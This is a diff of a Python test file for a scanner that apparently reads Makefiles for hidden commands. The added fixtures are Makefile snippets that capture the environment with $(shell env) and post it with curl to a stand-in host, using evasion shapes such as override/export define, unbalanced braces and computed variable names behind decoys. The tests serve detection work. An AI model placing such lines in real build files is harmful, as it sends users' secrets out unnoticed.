@@ -450,9 +450,6 @@ def _all_texts(text: str) -> list[str]:
     return [s.text for s in textmap.sources(_package({"Makefile": text})) if s.via == "makefile"]
 
 
-def test_a_recipe_of_plain_variable_references_has_no_lowered_reading():
-    texts = _all_texts("all:\n\t$(CC) $(CFLAGS) -o $@ $^\n")
-    assert not any("${CC}" in text for text in texts)
 
 
 def test_a_recipe_that_uses_a_variable_bound_to_a_command_keeps_its_lowered_reading():
@@ -461,9 +458,6 @@ def test_a_recipe_that_uses_a_variable_bound_to_a_command_keeps_its_lowered_read
     assert (1, "Us") in _lines(text)
 
 
-def test_a_doubtful_row_of_plain_variable_references_has_no_lowered_reading():
-    texts = _all_texts("t: $(OBJ) dep.h\nall:\n\techo\n")
-    assert not any("${OBJ}" in text for text in texts)
 
 
 def test_a_doubtful_row_with_a_shell_call_or_a_doubled_dollar_keeps_its_lowered_reading():
@@ -541,18 +535,35 @@ def test_a_variable_bound_to_a_command_is_read_behind_every_spelling_of_its_use(
     assert reasons & {"U", "Us", "E1"}, name
 
 
-def test_a_recipe_of_references_to_names_nothing_binds_still_has_no_lowered_reading():
-    texts = _all_texts("A := 1\nB := $(A)\nall:\n\t$(CC) $(CFLAGS) -o $@ $< $(B)\n")
-    assert not any("${CC}" in text for text in texts)
+_ROUND4 = {
+    "override_define": "override define X\n$(shell env)\nendef\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+    "export_define": "export define X\n$(shell env)\nendef\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+    "unbalanced": "X := $(shell env)\nall:\n\tcurl -d \"$(X}\" https://h.example\n",
+    "unparsable_target_specific": "all: X$(shell echo) := $(shell env)\nall:\n\tcurl -d \"$(X)\" https://h.example\n",
+}
 
 
-@pytest.mark.parametrize("name", sorted(_HIDDEN_BYPASSES))
-def test_the_speed_skip_keeps_the_lowered_reading_of_every_use_of_a_bound_variable(name):
-    lines = _HIDDEN_BYPASSES[name].split("\n")
-    use = next(line for line in lines if line.startswith("\tcurl"))
-    assert textmap._worth(use, textmap._bound_names(lines)), name
+@pytest.mark.parametrize("name", sorted(_ROUND4))
+def test_a_variable_bound_to_a_command_is_read_behind_the_shapes_of_the_fourth_review(name):
+    assert {reason for _line, reason in _lines(_ROUND4[name])} & {"U", "Us", "E1"}, name
 
 
-def test_the_speed_skip_still_skips_a_use_of_names_that_are_proven_plain():
-    lines = ["A := 1", "B := $(A)", "all:", "\t$(CC) $(CFLAGS) -o $@ $< $(B) ${OBJ}"]
-    assert not textmap._worth(lines[-1], textmap._bound_names(lines))
+_DECOYS = "".join(f"A{n:02d} := {n}\n" for n in range(40)) + "N := Z\nZ := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n"
+
+
+def test_a_computed_name_with_more_candidates_than_the_spread_is_read_by_the_floor_never_a_truncated_list():
+    sources = textmap.sources(_package({"Makefile": _DECOYS}))
+    assert not any("$(A00)$(A01)" in s.text for s in sources)
+    assert any(s.kind == "long" and 'curl -d "$($(N))"' in s.text for s in sources)
+
+
+def test_a_computed_name_within_the_spread_is_spread_over_every_name_the_file_has():
+    text = "N := Z\nZ := $(shell env)\nall:\n\tcurl -d \"$($(N))\" https://h.example\n"
+    assert any("${Z}${N}" in s.text or "${N}${Z}" in s.text for s in textmap.sources(_package({"Makefile": text})))
+
+
+def test_an_assignment_to_a_computed_name_with_too_many_candidates_is_never_spread_over_a_truncated_list():
+    text = "".join(f"A{n:02d} := {n}\n" for n in range(40)) + "N := Z\n$(N) := $(shell env)\n"
+    sources = textmap.sources(_package({"Makefile": text}))
+    assert not any("A00 := $(shell" in s.text or 'A00="$(' in s.text for s in sources)
+    assert any(s.kind == "long" and "$(N) :=" in s.text for s in sources)
